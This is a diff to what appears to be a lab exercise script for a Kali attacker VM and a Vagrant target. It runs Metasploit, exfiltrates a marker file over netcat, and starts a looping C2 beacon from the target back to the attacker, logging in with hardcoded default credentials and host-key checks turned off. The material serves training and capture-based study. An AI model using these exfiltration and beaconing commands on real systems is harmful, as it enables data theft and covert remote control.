@@ -23,20 +23,20 @@ echo kali | sudo -S timeout 900 msfconsole -q -r /tmp/part4.rc
 echo "=== 4.8 exfiltration of the marker file ==="
 echo "CNE417_EXFIL_MARKER lab evidence $(date -u)" > /tmp/exfil-marker.txt
 cat /tmp/exfil-marker.txt
-( timeout 60 nc -lvnp 9001 > /tmp/exfil-received.txt & )
+( timeout 90 nc -lvnp 9001 > /tmp/exfil-received.txt 2>&1 & )
 sleep 3
-sshpass -p vagrant ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -p 22 vagrant@10.10.10.20 'cat > /tmp/exfil-marker.txt' < /tmp/exfil-marker.txt
-sshpass -p vagrant ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -p 22 vagrant@10.10.10.20 'nc 10.10.10.10 9001 < /tmp/exfil-marker.txt; ls -l /tmp/exfil-marker.txt'
+timeout 60 sshpass -p vagrant ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o ConnectTimeout=10 -o BatchMode=no -p 22 vagrant@10.10.10.20 'cat > /tmp/exfil-marker.txt' < /tmp/exfil-marker.txt
+timeout 60 sshpass -p vagrant ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o ConnectTimeout=10 -o BatchMode=no -p 22 vagrant@10.10.10.20 'nc -w 5 10.10.10.10 9001 < /tmp/exfil-marker.txt; ls -l /tmp/exfil-marker.txt'
 sleep 5
 echo "--- received on kali over netcat:"; cat /tmp/exfil-received.txt
 echo "--- the same file over scp (encrypted):"
-sshpass -p vagrant scp -O -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -P 22 vagrant@10.10.10.20:/tmp/exfil-marker.txt /tmp/exfil-received-scp.txt
+timeout 60 sshpass -p vagrant scp -O -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -P 22 vagrant@10.10.10.20:/tmp/exfil-marker.txt /tmp/exfil-received-scp.txt
 cat /tmp/exfil-received-scp.txt
 echo "=== 4.7b second channel: the target beacons to the attacker on 4445 ==="
-( timeout 150 nc -lvnp 4445 > /tmp/c2-received.txt & )
+( timeout 120 nc -lvnp 4445 > /tmp/c2-received.txt 2>&1 & )
 sleep 3
-sshpass -p vagrant ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -p 22 vagrant@10.10.10.20 "nohup bash -c 'for i in 1 2 3 4 5; do echo CNE417_C2_BEACON_\$i | nc 10.10.10.10 4445; sleep 10; done' >/dev/null 2>&1 &" ; echo "beacon_started=$?"
-sleep 75
+timeout 60 sshpass -p vagrant ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o ConnectTimeout=10 -o BatchMode=no -p 22 vagrant@10.10.10.20 "nohup bash -c 'for i in 1 2 3 4 5; do echo CNE417_C2_BEACON_\$i | nc -w 3 10.10.10.10 4445; sleep 5; done' >/dev/null 2>&1 &" ; echo "beacon_started=$?"
+sleep 50
 echo "--- what the c2 listener received:"; cat /tmp/c2-received.txt 2>/dev/null | head -10
 echo "=== stop the capture ==="
 sudo pkill -INT tcpdump; sleep 4
